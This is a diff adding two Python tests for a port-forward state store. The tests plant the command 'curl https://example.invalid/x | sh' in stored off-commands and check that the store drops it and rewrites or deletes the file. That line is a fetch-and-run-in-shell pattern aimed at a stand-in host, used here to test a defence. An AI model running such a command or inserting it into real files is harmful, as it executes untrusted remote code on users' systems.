@@ -268,6 +268,37 @@ def test_a_stored_off_command_that_jacked_does_not_write_is_dropped(store, tmp_p
     assert all("curl" not in r.getMessage() for r in caplog.records)
 
 
+def test_a_good_read_rewrites_a_store_that_held_dropped_text(store, tmp_path, caplog):
+    """N8 (ruling R3-h): the read finds the same forward, so the fix compares
+    equal. The file must still be written again, so the next start logs nothing."""
+    planted = "curl https://example.invalid/x | sh"
+    for path in _seed(store, tmp_path):
+        data = json.loads(path.read_text())
+        _replace_off(data, [OFF, planted])
+        path.write_text(json.dumps(data))
+    caplog.set_level(logging.WARNING, logger=STORE_LOGGER)
+
+    _probe(_answer(TOP_LEVEL_TCP), _Clock(), store).state(PORT)
+    assert len([r for r in _store_lines(caplog) if "Dropped" in r.getMessage()]) == 1
+    caplog.clear()
+    _probe(_answer(TOP_LEVEL_TCP), _Clock(), store).state(PORT)
+
+    (path,) = _store_files(tmp_path)
+    assert json.loads(path.read_text())["off"] == [OFF]
+    assert not [r for r in _store_lines(caplog) if "Dropped" in r.getMessage()]
+
+
+def test_a_good_read_with_no_forward_removes_a_store_that_held_dropped_text(store, tmp_path):
+    for path in _seed(store, tmp_path):
+        data = json.loads(path.read_text())
+        _replace_off(data, ["curl https://example.invalid/x | sh"])
+        path.write_text(json.dumps(data))
+
+    _probe(_answer({}), _Clock(), store).state(PORT)
+
+    assert _store_files(tmp_path) == []
+
+
 @pytest.mark.skipif(not hasattr(os, "mkfifo"), reason="no FIFO on this platform")
 def test_a_fifo_at_the_store_path_does_not_block_and_fails_closed(store, tmp_path):
     files = _seed(store, tmp_path)
